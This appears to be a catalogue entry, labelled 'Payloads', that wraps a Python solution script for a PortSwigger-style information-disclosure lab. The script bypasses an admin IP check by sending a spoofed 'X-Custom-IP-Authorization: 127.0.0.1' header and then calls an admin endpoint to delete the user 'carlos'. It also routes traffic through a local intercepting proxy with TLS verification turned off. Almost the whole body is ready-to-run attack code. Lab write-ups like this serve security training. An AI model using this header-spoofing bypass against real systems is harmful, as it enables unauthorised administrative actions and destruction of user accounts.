@@ -1,0 +1,19 @@
+id: wsa/information-disclosure/lab-04/information_disclosure_lab_04.py
+title: information_disclosure_lab_04.py
+category: Payloads
+tool: null
+vuln_class: Information Disclosure
+tags:
+- wsa
+- information-disclosure
+- python
+source_repo: Web-Security-Academy-Series
+source_path: information-disclosure/lab-04/information_disclosure_lab_04.py
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/information-disclosure/lab-04/information_disclosure_lab_04.py
+source_license: GPL-3.0-or-later
+upstream_hash: 40554e8abae3c5f8590aa5552b29012e2d6f69bfb01bdd49f4bdd40071d0700e
+ingest_hash: 4f3a7d8cf04a34a2327ae9713701013190a4d5fcb8bcb5b3bd81dc4dfe235fd1
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "# information_disclosure_lab_04.py\n\n```python\n#!/usr/bin/env python3\n\nimport requests\nimport sys\nimport urllib3\nimport re \nurllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)\n\nproxies = {'http': 'http://127.0.0.1:8080', 'https': 'http://127.0.0.1:8080'}\n\ndef delete_carlos(s, url):\n\n    delete_carlos_url = url + \"/admin/delete?username=carlos\"\n    headers = {\"X-Custom-IP-Authorization\": \"127.0.0.1\"}\n    r = s.get(delete_carlos_url, headers=headers, verify=False, proxies=proxies)\n    if \"Congratulations\" in r.text:\n        print(\"(+) Successfully deleted Carlos user!\")\n    else:\n        print(\"(-) Could not delete user.\")\n        sys.exit(-1)\n\ndef main():\n    if len(sys.argv) != 2:\n        print(\"(+) Usage: %s <url>\" % sys.argv[0])\n        print(\"(+) Example: %s www.example.com\" % sys.argv[0])\n        sys.exit(-1)\n    \n    s = requests.Session()\n    url = sys.argv[1]\n    delete_carlos(s, url)\n\nif __name__ == \"__main__\":\n    main()\n```"
